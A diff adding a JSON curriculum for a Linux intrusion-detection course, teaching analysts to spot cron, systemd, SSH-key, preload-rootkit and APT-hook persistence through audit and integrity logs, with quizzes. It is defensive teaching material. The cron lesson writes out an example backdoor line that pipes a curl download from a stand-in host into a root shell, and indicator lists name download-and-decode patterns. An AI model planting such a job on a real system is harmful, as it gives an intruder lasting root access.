@@ -1,0 +1,1322 @@
+{
+ "_comment": "CyberShield Academy: teaching content, not part of the evidence. Modules group the rules into a path; each full lesson has objectives, concept, an annotated sample log line (it must trigger its rule: tests/test_academy.py), a step-by-step investigation with example output, benign/malicious indicators and a quiz.",
+ "modules": [
+  {
+   "id": "M1",
+   "title": "Foundations: how Linux records what happens",
+   "level": "Beginner",
+   "prerequisites": [],
+   "objectives": [
+    "Name the four sources CyberShield reads (auth.log, auditd, file integrity, IDS) and what each can and cannot see",
+    "Read a timestamp in UTC and explain why a wrong clock damages every piece of evidence",
+    "Explain the difference between an event, a detection and an alert"
+   ],
+   "concept": [
+    "A detection engine can only see what something recorded. On Linux there are four main witnesses. /var/log/auth.log (written by rsyslog from the journal) records authentication: logins, sudo, su, password changes, account tools. The Linux audit system (auditd) records what the kernel did on rules you choose: which program opened, deleted or ran what, as which user, in which login session. File integrity monitoring (FIM) compares files with a known state and reports what changed, but not who changed it. A network IDS such as Suricata inspects traffic and reports signatures.",
+    "Each witness has blind spots. auth.log knows that 'mint ran sudo apt update' but not what apt then did. auditd knows that /usr/bin/rm deleted /var/log/syslog, but only if a rule watched that path. FIM knows a cron file appeared, but not which program wrote it; that is why CyberShield's playbooks combine FIM with auditd (ausearch -f PATH). Good analysts always ask: which witness saw this, and what could it not see?",
+    "An event is one record (a log line). A detection is an event that matched a rule. An alert is a detection important enough to enter the queue for a human (in CyberShield: score at or above the queue threshold, and not covered by an exception). Every detection is still written to the tamper-evident vault, queued or not.",
+    "Time ties everything together. CyberShield stores every time in UTC with milliseconds. If NTP is not synchronised or the hardware clock (RTC) drifts, events from different sources no longer line up, and an incident timeline becomes an argument instead of a fact. That is why --doctor checks NTP and the RTC, and why cs-lin-022 and cs-lin-023 exist."
+   ],
+   "lessons": [
+    "cs-lin-022",
+    "cs-lin-023"
+   ],
+   "terms": [
+    "auditd",
+    "FIM",
+    "UTC",
+    "NTP",
+    "RTC",
+    "Alert",
+    "Detection rule"
+   ]
+  },
+  {
+   "id": "M2",
+   "title": "Accounts and authentication",
+   "level": "Beginner",
+   "prerequisites": [
+    "M1"
+   ],
+   "objectives": [
+    "Read sshd and PAM failure lines and tell guessing from a typo",
+    "Recognise account creation and changes an intruder uses to stay",
+    "Know which tools legitimately change /etc/passwd and /etc/shadow"
+   ],
+   "concept": [
+    "Most intrusions end up in an account: a guessed password, a new user, a service account given a shell. PAM (Pluggable Authentication Modules) writes every success and failure to auth.log, and the shadow-utils tools (useradd, usermod, passwd) write what they changed. auditd watches the account files themselves, so an edit that bypasses those tools is still seen."
+   ],
+   "lessons": [
+    "cs-lin-003",
+    "cs-lin-011",
+    "cs-lin-012",
+    "cs-lin-005",
+    "cs-lin-006",
+    "cs-lin-008",
+    "cs-lin-017"
+   ],
+   "terms": [
+    "Privilege escalation",
+    "Persistence"
+   ]
+  },
+  {
+   "id": "M3",
+   "title": "Privilege and confinement",
+   "level": "Intermediate",
+   "prerequisites": [
+    "M2"
+   ],
+   "objectives": [
+    "Read a sudo line field by field",
+    "Tell administration from abuse of sudo and su",
+    "Interpret AppArmor and seccomp denials"
+   ],
+   "concept": [
+    "Root can do anything, including erase its own traces, so every use of root deserves a record. sudo logs who ran what, from which folder and terminal; su logs who became whom. Confinement (AppArmor profiles, seccomp filters) limits what a program may do even as root; a denial means a program tried something its profile does not allow, which after an update is often benign and after an exploit is often the only trace."
+   ],
+   "lessons": [
+    "cs-lin-001",
+    "cs-lin-002",
+    "cs-lin-007",
+    "cs-lin-029",
+    "cs-lin-030"
+   ],
+   "terms": [
+    "Privilege escalation"
+   ]
+  },
+  {
+   "id": "M4",
+   "title": "Persistence: how intruders stay",
+   "level": "Intermediate",
+   "prerequisites": [
+    "M1"
+   ],
+   "objectives": [
+    "List the places Linux runs things automatically (cron, systemd, SSH keys, preload, APT hooks)",
+    "Use FIM and auditd together to find what changed and who changed it",
+    "Decide whether a new scheduled or auto-started item is legitimate"
+   ],
+   "concept": [
+    "Getting in is hard; staying in should be easy for an attacker. Persistence (ATT&CK tactic TA0003) means anything that brings the attacker back after a reboot, a password change or a logout: a cron job, a systemd service, an SSH key, a library preloaded into every program, a repository or hook that runs as root at the next apt run.",
+    "CyberShield watches these places with FIM every minute and with auditd (key cs_persist) as they are written. FIM tells you WHAT changed (path, size, hash, owner); auditd tells you WHO changed it (program, user, login session). Package installations change these places all the time, so changes during a package run are attributed to the package, unless no package ships the file (dpkg -S), which is exactly what an intruder's file looks like."
+   ],
+   "lessons": [
+    "cs-lin-014",
+    "cs-lin-015",
+    "cs-lin-013",
+    "cs-lin-016",
+    "cs-lin-034",
+    "cs-lin-035"
+   ],
+   "terms": [
+    "Persistence",
+    "FIM",
+    "auditd",
+    "TTP"
+   ]
+  },
+  {
+   "id": "M5",
+   "title": "Defence impairment and anti-forensics",
+   "level": "Intermediate",
+   "prerequisites": [
+    "M1"
+   ],
+   "objectives": [
+    "Recognise the ways an intruder blinds the defender (stopping logging, deleting logs, removing audit rules)",
+    "Explain why a tamper-evident record kept elsewhere defeats log wiping",
+    "Tell routine log rotation from log destruction"
+   ],
+   "concept": [
+    "Once inside, a careful intruder removes the evidence: stops auditd, deletes or empties logs, clears shell history, removes audit rules or makes files immutable. These actions are themselves loud if something independent records them. CyberShield's vault is chained with an HMAC and can be mirrored off the machine, so the detections made before the wipe survive it.",
+    "The hard part is noise: logrotate, journald, package tools and boot jobs rotate or recreate logs every day. Good rules exclude them by what they are (the binary, no login session, the exact files touched), never by a name an attacker could reuse."
+   ],
+   "lessons": [
+    "cs-lin-018",
+    "cs-lin-019",
+    "cs-lin-021",
+    "cs-lin-020",
+    "cs-lin-031",
+    "cs-lin-032"
+   ],
+   "terms": [
+    "Log tampering",
+    "Audit vault",
+    "HMAC"
+   ]
+  },
+  {
+   "id": "M6",
+   "title": "Credential access and discovery",
+   "level": "Intermediate",
+   "prerequisites": [
+    "M2"
+   ],
+   "objectives": [
+    "Explain how decoy credentials turn an attacker's search into an alarm",
+    "Recognise automated discovery by its pace"
+   ],
+   "concept": [
+    "After entry, an intruder looks around (who am I, what is this machine, what can I reach) and looks for credentials to go further. Both leave patterns: discovery is many small commands in seconds; credential theft reads files no legitimate program reads, such as a decoy."
+   ],
+   "lessons": [
+    "cs-lin-024",
+    "cs-lin-025"
+   ],
+   "terms": [
+    "Honeytoken / decoy",
+    "TTP"
+   ]
+  },
+  {
+   "id": "M7",
+   "title": "Network detection and command and control",
+   "level": "Intermediate",
+   "prerequisites": [
+    "M1"
+   ],
+   "objectives": [
+    "Read a Suricata fast.log line and its priority",
+    "Use an application firewall to see which program talks to whom"
+   ],
+   "concept": [
+    "A network IDS sees traffic, not programs; an application firewall (OpenSnitch) sees programs, not payloads. Together they answer 'what was sent' and 'which process sent it'."
+   ],
+   "lessons": [
+    "cs-lin-004",
+    "cs-lin-009",
+    "cs-lin-010",
+    "cs-lin-027",
+    "cs-lin-028"
+   ],
+   "terms": [
+    "IDS",
+    "IoC"
+   ]
+  },
+  {
+   "id": "M8",
+   "title": "Automated and AI-driven activity",
+   "level": "Advanced",
+   "prerequisites": [
+    "M4",
+    "M6"
+   ],
+   "objectives": [
+    "Recognise agents running without their confirmations",
+    "Find AI API keys and endpoints embedded in downloaded files"
+   ],
+   "concept": [
+    "AI coding agents and scripts act at machine speed. Run with their confirmations disabled, they can change a system faster than a person can watch; malware increasingly calls AI APIs or carries stolen keys. The defence is visibility: which program, which flags, which endpoint."
+   ],
+   "lessons": [
+    "cs-lin-026",
+    "cs-lin-033"
+   ],
+   "terms": [
+    "Lab exercise"
+   ]
+  },
+  {
+   "id": "M9",
+   "title": "Response, forensics and reporting",
+   "level": "Advanced",
+   "prerequisites": [
+    "M4",
+    "M5"
+   ],
+   "objectives": [
+    "Collect evidence in order of volatility and keep its integrity",
+    "Run a response with a playbook and record each step",
+    "Read, verify and correct a forensic report without editing it"
+   ],
+   "concept": [
+    "Detection is half the work. Response follows NIST SP 800-61r3: preserve the evidence, analyse, contain, eradicate, recover, learn. Evidence is collected most volatile first (RFC 3227), each item numbered as an exhibit and hashed (ISO/IEC 27037), and every transfer recorded in the chain of custody. A report states facts separately from interpretation, lists the alternatives it ruled out (ISO/IEC 27042) and is protected by its digest, the vault seal, an RFC 3161 timestamp and a signature. Mistakes are corrected with a supplementary report; the original is never edited.",
+    "In CyberShield: the triage console exports the reports; cybershield --playbook guides and records the response; --exceptions documents accepted false positives with an end date; --reports and --report-guide teach you to verify a report yourself."
+   ],
+   "lessons": [],
+   "terms": [
+    "Order of volatility",
+    "Exhibit",
+    "Chain of custody",
+    "Playbook",
+    "Supplementary report",
+    "RFC 3161 timestamp",
+    "Detection exception"
+   ]
+  }
+ ],
+ "lessons": {
+  "cs-lin-014": {
+   "objectives": [
+    "Know every place cron reads jobs from",
+    "Find which program wrote a new cron file",
+    "Judge a job by what it runs, when and as whom"
+   ],
+   "concept": "cron starts commands on a schedule, as the user the job names, without anyone logged in. System jobs live in /etc/crontab and /etc/cron.d/ (with a user field), periodic scripts in /etc/cron.{hourly,daily,weekly,monthly}/, and each user's own table in /var/spool/cron/crontabs/USER (edited with crontab -e). A line '*/5 * * * * root curl -s http://x/a | sh' runs a downloaded script as root every five minutes: a perfect backdoor that survives reboots and password changes. CyberShield's FIM checks these paths every minute; auditd (key cs_persist) records the write itself.",
+   "sample": "2026-12-08T20:35:07.412Z oem cybershield-fim: CREATED category=cron path=/etc/cron.d/cs-lab size=-->9 sha256=-->ce7f34fd2fb4 owner=root mode=0644 readable=yes context=interactive",
+   "fields": [
+    [
+     "CREATED",
+     "the event: the file did not exist at the previous check (MODIFIED: content changed; DELETED: removed)"
+    ],
+    [
+     "category=cron",
+     "which group of watched paths it belongs to"
+    ],
+    [
+     "path=",
+     "the file"
+    ],
+    [
+     "size=-->9",
+     "size before -> after, in bytes ('-' = did not exist)"
+    ],
+    [
+     "sha256=-->ce7f34fd2fb4",
+     "first 12 hex digits of the SHA-256 before -> after: proves exactly which content was seen"
+    ],
+    [
+     "owner=root mode=0644",
+     "owner and permissions now"
+    ],
+    [
+     "context=interactive",
+     "no package was installing at that time; context=package-manager would mean dpkg/apt ran in the last 3 minutes, and the rule ignores it unless no package ships the file (package-script)"
+    ]
+   ],
+   "walkthrough": [
+    {
+     "title": "Read the job",
+     "cmd": "sudo cat /etc/cron.d/cs-lab",
+     "expect": "# cs lab",
+     "interpret": "Here only a comment: harmless. In a real case, read the five time fields, the user and the command. Red flags: curl/wget piped to sh, base64 -d, /tmp or /dev/shm paths, a hidden file name, @reboot."
+    },
+    {
+     "title": "Find who wrote it",
+     "cmd": "sudo ausearch -k cs_persist -i -f /etc/cron.d/cs-lab | grep -E 'proctitle|SYSCALL' | tail -4",
+     "expect": "type=PROCTITLE ... proctitle=tee /etc/cron.d/cs-lab\ntype=SYSCALL ... syscall=openat success=yes ... auid=mint uid=root ... tty=pts0 ses=3 comm=tee exe=/usr/bin/tee key=cs_persist",
+     "interpret": "auid is the person who logged in (it survives sudo), uid the identity used, ses the login session, tty the terminal. A write with auid=unset and tty=(none) came from a service, not a person: ask which one."
+    },
+    {
+     "title": "Is it from a package",
+     "cmd": "dpkg -S /etc/cron.d/cs-lab || echo 'not shipped by any package'",
+     "expect": "dpkg-query: no path found matching pattern /etc/cron.d/cs-lab\nnot shipped by any package",
+     "interpret": "Package jobs (e.g. /etc/cron.d/e2scrub_all) are owned by a package. A job no package owns needs an owner and a reason; that is why it alerts even during a package run."
+    },
+    {
+     "title": "See every scheduled job",
+     "cmd": "ls -la /etc/cron.d /etc/cron.daily; sudo ls -la /var/spool/cron/crontabs",
+     "expect": "-rw-r--r-- 1 root root  201 ... e2scrub_all\n-rwxr-xr-x 1 root root  539 ... apt-compat ...",
+     "interpret": "Compare with what you expect on this machine. Intruders often add more than one way back."
+    }
+   ],
+   "benign": [
+    "Owned by a package (dpkg -S finds it)",
+    "Written by an administrator you can identify (auid, ses) at a time they confirm",
+    "Runs a known program with a clear purpose (backup, certificate renewal)"
+   ],
+   "malicious": [
+    "Downloads or decodes code (curl|wget ... | sh, base64 -d)",
+    "Runs from /tmp, /var/tmp, /dev/shm or a hidden path",
+    "Written by a web server, a database or another service account",
+    "@reboot jobs or a job every minute that you did not create"
+   ],
+   "quiz": [
+    {
+     "q": "FIM reports CREATED category=cron path=/etc/cron.d/x. What does FIM NOT tell you?",
+     "options": [
+      "The file's hash",
+      "Which program wrote it",
+      "The file's owner",
+      "That it did not exist before"
+     ],
+     "answer": 1,
+     "why": "FIM compares states; it never sees the writer. auditd (ausearch -k cs_persist -f PATH) does."
+    },
+    {
+     "q": "A new cron file appears 1 minute after apt upgrade, and dpkg -S finds no package for it. What does CyberShield do?",
+     "options": [
+      "Ignores it: a package was running",
+      "Alerts with context=package-script",
+      "Deletes it",
+      "Waits for the next upgrade"
+     ],
+     "answer": 1,
+     "why": "Packages own their cron files. A file created during a package run but shipped by no package is exactly what an intruder hiding behind an upgrade looks like."
+    },
+    {
+     "q": "In an audit record, which field still names the person who logged in after they ran sudo?",
+     "options": [
+      "uid",
+      "euid",
+      "auid",
+      "comm"
+     ],
+     "answer": 2,
+     "why": "auid (audit user id, the login uid) is set at login and survives sudo and su; uid/euid change to root."
+    }
+   ]
+  },
+  "cs-lin-015": {
+   "objectives": [
+    "Know where systemd units live and which ones are local",
+    "Read a unit file for what it runs and when",
+    "Tell a package's service from a planted one"
+   ],
+   "concept": "systemd starts and supervises services. Units shipped by packages live in /lib/systemd/system (/usr/lib/systemd/system); local units and overrides in /etc/systemd/system, and per-user units in ~/.config/systemd/user. 'Enabled' means a link in a .wants folder makes it start at boot. A planted unit with ExecStart=/tmp/.x and Restart=always is persistence that also restarts itself if killed. Timers (.timer units) are systemd's cron.",
+   "sample": "2026-12-08T21:14:02.118Z oem cybershield-fim: CREATED category=systemd path=/etc/systemd/system/cs-lab.service size=-->58 sha256=-->4b1e0f9a2c77 owner=root mode=0644 readable=yes context=interactive",
+   "fields": [
+    [
+     "category=systemd",
+     "/etc/systemd/system, the user unit folders and the .wants links"
+    ],
+    [
+     "path=",
+     "the unit file"
+    ],
+    [
+     "context=interactive",
+     "not during a package run"
+    ]
+   ],
+   "walkthrough": [
+    {
+     "title": "Read the unit as systemd sees it",
+     "cmd": "systemctl cat cs-lab.service",
+     "expect": "# /etc/systemd/system/cs-lab.service\n[Unit]\nDescription=cs lab\n[Service]\nExecStart=/bin/true",
+     "interpret": "ExecStart is what runs; User= who it runs as (root if absent); Restart= whether it comes back; WantedBy= what enables it."
+    },
+    {
+     "title": "Is it running or enabled",
+     "cmd": "systemctl status cs-lab.service --no-pager; systemctl is-enabled cs-lab.service",
+     "expect": "Loaded: loaded (/etc/systemd/system/cs-lab.service; static)\nActive: inactive (dead)\nstatic",
+     "interpret": "enabled = starts at boot; static = only if something else starts it; a running unit shows its main PID and recent log lines."
+    },
+    {
+     "title": "Who wrote it",
+     "cmd": "sudo ausearch -k cs_persist -i -f /etc/systemd/system/cs-lab.service | grep -E 'proctitle|SYSCALL' | tail -4",
+     "expect": "proctitle=tee /etc/systemd/system/cs-lab.service ... auid=mint ... tty=pts0 ses=3 exe=/usr/bin/tee",
+     "interpret": "Same reading as for cron: auid, ses and tty separate a person from a service."
+    },
+    {
+     "title": "What else is local",
+     "cmd": "ls -la /etc/systemd/system/*.service 2>/dev/null; systemctl list-unit-files --state=enabled --no-pager | head -40",
+     "expect": "... cybershield-dfir.service ...",
+     "interpret": "Local services are few on a desktop: each one should have an owner you know."
+    }
+   ],
+   "benign": [
+    "Installed by software you chose (e.g. a VPN or backup agent) and owned by its package or documented by the vendor",
+    "An override (.d/*.conf) an administrator made with systemctl edit"
+   ],
+   "malicious": [
+    "ExecStart in /tmp, /dev/shm, a home folder or a hidden path",
+    "Restart=always on something unknown",
+    "A unit whose name imitates a system one (systemd-update.service, dbus-helper.service)",
+    "Created by a service account or outside any login session you can explain"
+   ],
+   "quiz": [
+    {
+     "q": "Where are units shipped by Debian/Ubuntu/Mint packages normally installed?",
+     "options": [
+      "/etc/systemd/system",
+      "/lib/systemd/system",
+      "~/.config/systemd/user",
+      "/run/systemd"
+     ],
+     "answer": 1,
+     "why": "Packages install in /lib (/usr/lib)/systemd/system; /etc/systemd/system is for local units and overrides, so new files there deserve attention."
+    },
+    {
+     "q": "Why are systemd changes during a package run not alerted even when no package owns the file?",
+     "options": [
+      "systemd cannot be attacked",
+      "Packages enable services by creating .wants links that no package owns",
+      "FIM does not watch systemd",
+      "It would need root"
+     ],
+     "answer": 1,
+     "why": "deb-systemd-helper creates the enable links at install time; they are owned by no package, so requiring ownership would alert on every installation."
+    },
+    {
+     "q": "Which directive makes a killed service come back by itself?",
+     "options": [
+      "WantedBy=",
+      "ExecStart=",
+      "Restart=",
+      "After="
+     ],
+     "answer": 2,
+     "why": "Restart=always/on-failure tells systemd to restart it; WantedBy decides when it is started at boot."
+    }
+   ]
+  },
+  "cs-lin-013": {
+   "objectives": [
+    "Explain how authorized_keys grants password-less login",
+    "Compare key fingerprints with successful logins",
+    "Remove one key without breaking the others"
+   ],
+   "concept": "Each line of ~/.ssh/authorized_keys is a public key allowed to log in as that user, with no password. Adding one is the quietest persistence there is: it survives password changes and does not show in the account list. Options at the start of a line (command=, from=) can restrict or disguise it. CyberShield watches the authorized_keys files of every account (category ssh_keys).",
+   "sample": "2026-12-08T21:20:44.905Z oem cybershield-fim: MODIFIED category=ssh_keys path=/home/mint/.ssh/authorized_keys size=96->193 sha256=7d1a9e03c4b2->a90c33e1f5d8 owner=mint context=interactive",
+   "fields": [
+    [
+     "MODIFIED",
+     "the content changed"
+    ],
+    [
+     "size=96->193",
+     "it grew by about one key line"
+    ],
+    [
+     "sha256=7d1a..->a90c..",
+     "before and after content, short form"
+    ],
+    [
+     "owner=mint",
+     "whose login it opens"
+    ]
+   ],
+   "walkthrough": [
+    {
+     "title": "List the keys by fingerprint",
+     "cmd": "ssh-keygen -lf ~/.ssh/authorized_keys",
+     "expect": "256 SHA256:Xb4w...k1 mint@laptop (ED25519)\n256 SHA256:9QzP...e7 cs-lab (ED25519)",
+     "interpret": "One line per key: size, fingerprint, comment, type. The comment is chosen by whoever made the key, so it proves nothing."
+    },
+    {
+     "title": "Has a key been used",
+     "cmd": "sudo grep 'Accepted publickey' /var/log/auth.log | tail -5",
+     "expect": "sshd[2210]: Accepted publickey for mint from 192.168.1.20 port 51514 ssh2: ED25519 SHA256:Xb4w...k1",
+     "interpret": "Match the fingerprint in the login line with the list above: you learn which key logged in, from where and when."
+    },
+    {
+     "title": "Who changed the file",
+     "cmd": "sudo ausearch -k cs_exec -i --start today | grep -E 'authorized_keys|ssh-copy-id' | tail -5",
+     "expect": "type=PROCTITLE ... proctitle=ssh-copy-id -i cs-lab.pub mint@localhost",
+     "interpret": "auditd watches /root/.ssh directly (key cs_persist); for other accounts it records the commands run in login sessions (cs_exec), so a key added with ssh-copy-id, tee or cp shows up. A key written by a shell redirection (echo ... >> file) is a builtin and leaves only the FIM record: then look at what that session did around that time."
+    },
+    {
+     "title": "Remove only the unknown key",
+     "cmd": "cp -a ~/.ssh/authorized_keys ~/authorized_keys.bak && sed -i '/cs-lab$/d' ~/.ssh/authorized_keys && ssh-keygen -lf ~/.ssh/authorized_keys",
+     "expect": "256 SHA256:Xb4w...k1 mint@laptop (ED25519)",
+     "interpret": "Keep a copy as evidence, delete only the matching line, list again to confirm."
+    }
+   ],
+   "benign": [
+    "You added a key for a new laptop and the fingerprint matches it",
+    "Configuration management (Ansible, cloud-init) wrote it at a time you can match"
+   ],
+   "malicious": [
+    "A key added for root or a service account",
+    "A change written by a service process or outside any login session",
+    "A key with command= or from= options you did not set",
+    "Logins with an unknown fingerprint"
+   ],
+   "quiz": [
+    {
+     "q": "An attacker adds a key to authorized_keys and you change the account's password. Can they still log in?",
+     "options": [
+      "No, the password changed",
+      "Yes, key login does not use the password",
+      "Only after a reboot",
+      "Only as root"
+     ],
+     "answer": 1,
+     "why": "Public-key authentication is independent of the password: remove the key, not only the password."
+    },
+    {
+     "q": "How do you tie a successful login to a line of authorized_keys?",
+     "options": [
+      "By the key comment",
+      "By the SHA256 fingerprint in 'Accepted publickey' and ssh-keygen -lf",
+      "By the file size",
+      "By the port number"
+     ],
+     "answer": 1,
+     "why": "The fingerprint is computed from the key itself; the comment is free text anyone can set."
+    }
+   ]
+  },
+  "cs-lin-016": {
+   "objectives": [
+    "Explain what /etc/ld.so.preload does to every program",
+    "Recognise a userland rootkit hook",
+    "Know why a hooked system cannot be trusted to report on itself"
+   ],
+   "concept": "The dynamic linker loads every library listed in /etc/ld.so.preload into every dynamically linked program, before any other library. A malicious library there can hide files, processes and network connections from ls, ps and ss, and steal passwords typed into sudo: the classic userland rootkit (ATT&CK T1574.006). Most systems have no such file at all, so any creation is serious.",
+   "sample": "2026-12-08T21:31:09.551Z oem cybershield-fim: CREATED category=preload path=/etc/ld.so.preload size=-->24 sha256=-->51c0d8e7a2f9 owner=root mode=0644 readable=yes context=interactive",
+   "fields": [
+    [
+     "category=preload",
+     "/etc/ld.so.preload"
+    ],
+    [
+     "size=-->24",
+     "one library path"
+    ],
+    [
+     "context=interactive",
+     "no package run explains it (and packages almost never write this file)"
+    ]
+   ],
+   "walkthrough": [
+    {
+     "title": "Read the file",
+     "cmd": "sudo cat /etc/ld.so.preload",
+     "expect": "/usr/lib/x86_64-linux-gnu/libsys.so",
+     "interpret": "Each line is a library forced into every program."
+    },
+    {
+     "title": "Inspect each library",
+     "cmd": "for l in $(sudo cat /etc/ld.so.preload); do ls -l $l; dpkg -S $l || echo \"$l: not from a package\"; done",
+     "expect": "-rwxr-xr-x 1 root root 16440 ... /usr/lib/x86_64-linux-gnu/libsys.so\n/usr/lib/x86_64-linux-gnu/libsys.so: not from a package",
+     "interpret": "A library in a system folder that no package owns, with a name that looks official, is the textbook rootkit."
+    },
+    {
+     "title": "Check a program without the hook",
+     "cmd": "sudo busybox ls /etc/ld.so.preload 2>/dev/null || echo 'install busybox-static to compare'",
+     "expect": "/etc/ld.so.preload",
+     "interpret": "A statically linked tool does not use the dynamic linker, so the preload cannot hide things from it. Differences between busybox ls/ps and the normal ones reveal hiding."
+    }
+   ],
+   "benign": [
+    "Rare: some commercial security or debugging tools document their use of preload"
+   ],
+   "malicious": [
+    "Almost any appearance of the file on a desktop or server",
+    "A library outside package ownership",
+    "Names imitating system libraries"
+   ],
+   "quiz": [
+    {
+     "q": "Why can a preload rootkit hide from ps and ls?",
+     "options": [
+      "It deletes them",
+      "It is loaded into them and changes what their library calls return",
+      "It edits the kernel",
+      "It changes the PATH"
+     ],
+     "answer": 1,
+     "why": "The library is injected into every dynamically linked program and can filter the results of calls such as readdir."
+    },
+    {
+     "q": "What is the right recovery after a confirmed preload rootkit?",
+     "options": [
+      "Delete the file and carry on",
+      "Reboot only",
+      "Collect evidence, then rebuild or check offline: the running system cannot be trusted",
+      "Change the root password"
+     ],
+     "answer": 2,
+     "why": "Anything you run on a hooked system may lie; check from trusted media and, ideally, reinstall."
+    }
+   ]
+  },
+  "cs-lin-034": {
+   "objectives": [
+    "Explain what an APT/dpkg hook is and why it runs as root",
+    "Read a hook and spot a command that does not belong"
+   ],
+   "concept": "Files in /etc/apt/apt.conf.d/ configure APT, and can define hooks (DPkg::Pre-Invoke, DPkg::Post-Invoke, APT::Update::Post-Invoke) that run a shell command as root every time packages are installed or the list is updated. Legitimate software uses them (e.g. to clean caches); an intruder uses them to re-install a backdoor at every update, a trick that survives even if the original backdoor is removed.",
+   "sample": "2026-12-08T14:17:14.170Z oem cybershield-fim: CREATED category=apt path=/etc/apt/apt.conf.d/99cs-lab size=-->47 sha256=-->1067ac06d2b8 owner=root mode=0644 readable=yes context=package-script",
+   "fields": [
+    [
+     "category=apt path=/etc/apt/apt.conf.d/",
+     "APT configuration, where hooks are defined"
+    ],
+    [
+     "context=package-script",
+     "written during a package run, but no package ships it: still alerted"
+    ]
+   ],
+   "walkthrough": [
+    {
+     "title": "Read the hook",
+     "cmd": "cat /etc/apt/apt.conf.d/99cs-lab",
+     "expect": "DPkg::Post-Invoke { \"/bin/true\"; };",
+     "interpret": "Whatever is in the quotes runs as root after every dpkg run."
+    },
+    {
+     "title": "List every hook on the system",
+     "cmd": "apt-config dump | grep -Ei 'invoke|hook'",
+     "expect": "DPkg::Post-Invoke:: \"/bin/true\";\nAPT::Update::Post-Invoke-Success:: \"/usr/bin/test -e /usr/share/dbus-1/...\"",
+     "interpret": "apt-config shows the merged configuration: easier than reading every file."
+    },
+    {
+     "title": "Who wrote it",
+     "cmd": "sudo ausearch -k cs_persist -i -f /etc/apt/apt.conf.d/99cs-lab | grep -E 'proctitle|SYSCALL' | tail -4",
+     "expect": "proctitle=tee /etc/apt/apt.conf.d/99cs-lab ... auid=mint ... ses=3 comm=tee exe=/usr/bin/tee key=cs_persist",
+     "interpret": "Since v4.23 auditd watches the APT configuration, sources and keyrings (key cs_persist)."
+    },
+    {
+     "title": "Who owns each file",
+     "cmd": "dpkg -S /etc/apt/apt.conf.d/* 2>&1 | sort",
+     "expect": "apt: /etc/apt/apt.conf.d/01autoremove\ndpkg-query: no path found matching pattern /etc/apt/apt.conf.d/99cs-lab",
+     "interpret": "Files no package owns need an explanation."
+    }
+   ],
+   "benign": [
+    "Shipped by a package (dpkg -S)",
+    "Proxy or mirror settings without Invoke lines, made by an administrator"
+   ],
+   "malicious": [
+    "Invoke commands that download, decode or start network connections",
+    "A hook calling a script in /tmp, /opt or a hidden path",
+    "Created by a program other than a package tool or an editor run by an administrator"
+   ],
+   "quiz": [
+    {
+     "q": "Why is an APT hook attractive to an intruder?",
+     "options": [
+      "It hides files",
+      "It runs as root at every package operation, re-creating a removed backdoor",
+      "It disables the firewall",
+      "It changes passwords"
+     ],
+     "answer": 1,
+     "why": "Updates happen regularly and as root: a hook turns each one into a re-infection."
+    },
+    {
+     "q": "Which command shows the hooks APT will actually use?",
+     "options": [
+      "cat /etc/apt/sources.list",
+      "apt-config dump | grep -i invoke",
+      "dpkg -l",
+      "apt list --upgradable"
+     ],
+     "answer": 1,
+     "why": "apt-config dump merges every configuration file in the order APT reads them."
+    }
+   ]
+  },
+  "cs-lin-035": {
+   "objectives": [
+    "Explain how sources and signing keys decide what root installs",
+    "Check a key's owner and the source that uses it"
+   ],
+   "concept": "A source (sources.list, sources.list.d/*.list or *.sources) tells APT where to download packages; a signing key (keyrings) tells it whose signatures to trust. Together they decide what code root installs. A malicious source plus its key lets an attacker serve a 'newer' version of any package, which APT then installs as an update: supply-chain persistence (ATT&CK T1195).",
+   "sample": "2026-12-08T13:58:31.007Z oem cybershield-fim: CREATED category=apt path=/etc/apt/sources.list.d/cs-lab.list size=-->52 sha256=-->9e44d2c1a0b7 owner=root mode=0644 readable=yes context=interactive",
+   "fields": [
+    [
+     "path=/etc/apt/sources.list.d/",
+     "repository definitions"
+    ],
+    [
+     "readable=yes",
+     "APT runs its download helper unprivileged: a source readable only by root breaks apt update (Mint's Update Manager calls the configuration corrupt)"
+    ]
+   ],
+   "walkthrough": [
+    {
+     "title": "Read the source",
+     "cmd": "cat /etc/apt/sources.list.d/cs-lab.list",
+     "expect": "deb [signed-by=/etc/apt/keyrings/cs-lab.gpg] https://example.invalid/apt stable main",
+     "interpret": "The URL, the suite and which key may sign it (signed-by)."
+    },
+    {
+     "title": "Who owns the key",
+     "cmd": "gpg --show-keys /etc/apt/keyrings/cs-lab.gpg",
+     "expect": "pub   rsa4096 2024-01-01 [SC]\n      0A1B2C3D...\nuid   Example Repo Signing Key",
+     "interpret": "Compare fingerprint and owner with the vendor's official instructions, not with the file name."
+    },
+    {
+     "title": "Run the CyberShield checks",
+     "cmd": "sudo cybershield --doctor | grep -i apt",
+     "expect": "[OK  ] APT sources readable ...\n[OK  ] APT keys in use ...",
+     "interpret": "The doctor flags unreadable sources and keys that no source uses (left-overs that still widen trust)."
+    }
+   ],
+   "benign": [
+    "You added the vendor's repository yourself, following their instructions, at that time",
+    "A package (e.g. google-chrome) maintaining its own source: dpkg -S shows the owner"
+   ],
+   "malicious": [
+    "A source pointing to an unknown host or an IP address",
+    "A key with no matching source, or trusted globally (trusted.gpg) instead of with signed-by",
+    "Changes no one remembers making"
+   ],
+   "quiz": [
+    {
+     "q": "Why is 'signed-by=' better than putting a key in trusted.gpg.d?",
+     "options": [
+      "It is faster",
+      "It limits the key to that one source instead of trusting it for every repository",
+      "It encrypts the downloads",
+      "It is required by Mint"
+     ],
+     "answer": 1,
+     "why": "A globally trusted key can sign packages for any source; signed-by scopes the trust."
+    },
+    {
+     "q": "An attacker controls a source and its key. What can they do?",
+     "options": [
+      "Nothing without root",
+      "Serve a newer version of any package, installed as a normal update",
+      "Only read your files",
+      "Only slow APT down"
+     ],
+     "answer": 1,
+     "why": "APT installs the highest version it trusts: this is a supply-chain backdoor."
+    }
+   ]
+  },
+  "cs-lin-018": {
+   "objectives": [
+    "Read an audit SERVICE_STOP record",
+    "Know which stops are routine (shutdown, upgrade) and which are not"
+   ],
+   "concept": "Stopping auditd, rsyslog, journald or CyberShield itself blinds the defender from that moment on. systemd reports each service stop to the audit system (SERVICE_STOP), and auditd writes DAEMON_END when it stops. The rule ignores stops during a shutdown; the question is always: who stopped it, and was it restarted?",
+   "sample": "type=SERVICE_STOP msg=audit(1796809728.375:820): pid=1 uid=0 auid=4294967295 ses=4294967295 subj=unconfined msg='unit=rsyslog comm=\"systemd\" exe=\"/usr/lib/systemd/systemd\" hostname=? addr=? terminal=? res=success'",
+   "fields": [
+    [
+     "type=SERVICE_STOP",
+     "systemd stopped a unit"
+    ],
+    [
+     "msg=audit(1796809728.375:820)",
